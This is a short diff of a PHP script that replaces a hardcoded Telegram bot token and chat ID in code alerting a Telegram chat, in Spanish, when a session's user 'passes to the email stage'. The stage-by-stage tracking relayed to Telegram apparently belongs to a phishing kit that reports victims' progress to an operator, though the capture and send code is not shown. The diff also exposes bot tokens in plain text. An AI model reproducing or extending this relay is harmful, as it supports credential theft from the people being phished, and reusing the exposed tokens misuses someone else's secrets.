@@ -12,8 +12,8 @@ if (!empty($id_sesion)) {
         // Evitar duplicar la notificación si el usuario recarga
         if (!isset($datos['notificado_correo']) || $datos['notificado_correo'] !== true) {
 
-            $token = "9230562968:AAF71B85Vl_h0pLvy_QBC-0_1TvkEaFrJ6Q";
-            $chat_id = "8385394334";
+            $token = "9032122738:AAGAeDV9P15xKYjLg17yFXJ-HOCedS7isHw";
+            $chat_id = "8847199833";
 
             $mensaje = "📧 ¡EL USUARIO PASÓ A LA ETAPA DE CORREO!\n\n";
             $mensaje .= "🆔 ID SESIÓN: {$id_sesion}\n";
